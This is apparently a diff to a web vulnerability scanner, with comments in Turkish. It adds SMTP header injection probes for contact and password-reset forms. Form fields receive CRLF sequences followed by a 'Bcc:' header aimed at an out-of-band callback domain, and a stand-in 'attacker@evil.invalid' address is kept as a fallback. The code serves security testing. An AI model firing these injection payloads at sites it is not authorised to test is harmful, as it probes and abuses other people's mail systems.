@@ -14,6 +14,8 @@ from websecure.scanners.base import BaseScanner
 from websecure.core.http import hardened_session as _hardened_session
 from websecure.core.reporting import add_result as _add_result
 from websecure.core.utils.helpers import strip_reflections
+from websecure.core.payloads import get_active_oob_domain
+from websecure.core.form_parser import classify_input_context
 
 
 def _unechoed_body(text: str, payload: str) -> str:
@@ -123,8 +125,13 @@ def _build_finding(technique: str, url: str, seq: str, evidence: Dict) -> Dict:
 # ---------------------------------------------------------------------------
 # Backward-compatible run() — calls basic probes AND CRLFScanner (Adim 5)
 # ---------------------------------------------------------------------------
-def run(url: str, session=None, debug: bool = False, auth_ctx: Any = None, **_) -> List[Dict]:
-    """Test url for CRLF injection. Returns list of finding dicts."""
+def run(url: str, session=None, debug: bool = False, auth_ctx: Any = None,
+        forms: Optional[List[Dict]] = None, **_) -> List[Dict]:
+    """Test url for CRLF injection. Returns list of finding dicts.
+
+    *forms*: keşfedilen formlar — e-posta gönderen formların alanlarına SMTP
+    başlık enjeksiyonu (``Bcc:`` → OAST adresi) atılır; kanıt interactsh'e düşen
+    SMTP etkileşimidir (oast_verification fazı raporlar)."""
     if debug:
         logger.setLevel(logging.DEBUG)
     results: List[Dict] = []
@@ -187,6 +194,12 @@ def run(url: str, session=None, debug: bool = False, auth_ctx: Any = None, **_) 
         results.extend(adv_results)
     except Exception as exc:
         logger.debug("[CRLF] CRLFScanner advanced phase failed: %s", exc)
+
+    if forms:
+        try:
+            SMTPHeaderInjectionProber(session=session, debug=debug).probe_forms(forms)
+        except Exception as exc:
+            logger.debug("[CRLF] SMTP form probe failed: %s", exc)
 
     return results
 
@@ -735,6 +748,16 @@ class CRLFXSSProber(BaseScanner):
 # SMTP / Email Header Injection Prober
 # =============================================================================
 
+# SMTP başlık enjeksiyonu alıcısının yerel kısmı: interactsh'e düşen SMTP
+# etkileşiminde bu önek görülürse etkileşimin kaynağı bu yüktür (_finalize okur).
+MAIL_INJECTION_LOCALPART = "ws-mailhdr"
+_MAIL_HEADER_CONTEXTS = frozenset({"email", "name", "comment"})
+_MAIL_HEADER_NAME_RX = re.compile(
+    r"(subject|konu|from|reply|sender|recipient|\bto\b|\bcc\b|bcc)", re.I)
+_NON_TEXT_TYPES = frozenset({"submit", "button", "image", "reset", "file",
+                             "hidden", "checkbox", "radio", "password"})
+
+
 class SMTPHeaderInjectionProber(BaseScanner):
     """
     SMTP header injection — contact/mail form parametrelerine CR/LF + extra header enjekte et.
@@ -758,7 +781,9 @@ class SMTPHeaderInjectionProber(BaseScanner):
             if any(kw in p.lower() for kw in ("email", "mail", "to", "from", "reply", "cc", "bcc", "sender", "recipient"))
         ] or params[:3]
 
-        canary_email = "attacker@evil.invalid"
+        # Canlı OAST alanı varsa gerçekten gözlenebilir alıcı; yoksa çözülmeyen ad.
+        _dom = get_active_oob_domain()
+        canary_email = f"{MAIL_INJECTION_LOCALPART}@{_dom}" if _dom else "attacker@evil.invalid"
 
         for param in email_params:
             for seq in self._CRLF_SEQS:
@@ -824,3 +849,59 @@ class SMTPHeaderInjectionProber(BaseScanner):
                     return results
 
         return results
+
+    # -- form alanları (iletişim / kayıt / şifre sıfırlama formları) -------------
+
+    _FORM_SEQS = ("\r\n", "\n", "%0d%0a")
+    _MAX_FORMS = 8
+
+    @staticmethod
+    def _mail_fields(inputs: List[Dict]) -> List[Dict]:
+        """E-posta başlığına girebilecek alanlar: e-posta, ad, konu, mesaj."""
+        out = []
+        for inp in inputs or []:
+            if not isinstance(inp, dict) or not inp.get("name"):
+                continue
+            if str(inp.get("type") or "text").lower() in _NON_TEXT_TYPES:
+                continue
+            if (classify_input_context(inp) in _MAIL_HEADER_CONTEXTS
+                    or _MAIL_HEADER_NAME_RX.search(str(inp["name"]))):
+                out.append(inp)
+        return out
+
+    def probe_forms(self, forms: List[Dict]) -> int:
+        """E-posta alanı olan formların başlığa giden alanlarına ``Bcc:`` enjekte et.
+
+        Sunucu alanı mail başlığına süzmeden koyarsa ``Bcc`` satırı ayrı başlık
+        olur ve ileti OAST alanımızdaki adrese de gider → interactsh SMTP
+        etkileşimi kaydeder (kesin kanıt, yansımaya gerek yok). Eskiden yalnız URL
+        parametreleri ve gözlenemeyen ``@evil.invalid`` deneniyordu; iletişim
+        formunun alanlarına hiç yük gitmiyordu. Gönderilen istek sayısını döner."""
+        dom = get_active_oob_domain()
+        if not dom:
+            logger.info("[SMTP] OAST alanı yok — form başlık enjeksiyonu gözlenemez, atlandı")
+            return 0
+        sent = 0
+        mail_forms = [f for f in forms or [] if isinstance(f, dict) and f.get("action")
+                      and any(classify_input_context(i) == "email"
+                              for i in f.get("inputs") or [] if isinstance(i, dict))]
+        for form in mail_forms[:self._MAX_FORMS]:
+            inputs = form.get("inputs") or []
+            method = str(form.get("method") or "POST").upper()
+            base = self.form_base_data(inputs)
+            captured = form if form.get("source") == "spa_submit_capture" else None
+            for inp in self._mail_fields(inputs):
+                name = inp["name"]
+                tag = re.sub(r"[^a-z0-9]", "", str(name).lower())[:20] or "f"
+                rcpt = f"{MAIL_INJECTION_LOCALPART}-{tag}@{dom}"
+                prefix = str(base.get(name) or "test")
+                for seq in self._FORM_SEQS:
+                    data = dict(base)
+                    data[name] = f"{prefix}{seq}Bcc: {rcpt}"
+                    sent += len(self.submit_form_variants(form["action"], data, method,
+                                                          timeout=10, form=captured))
+        if mail_forms:
+            logger.info("[SMTP] %d e-posta formuna Bcc başlık enjeksiyonu: %d istek "
+                        "(kanıt OAST SMTP etkileşimi olarak raporlanır)",
+                        min(len(mail_forms), self._MAX_FORMS), sent)
+        return sent
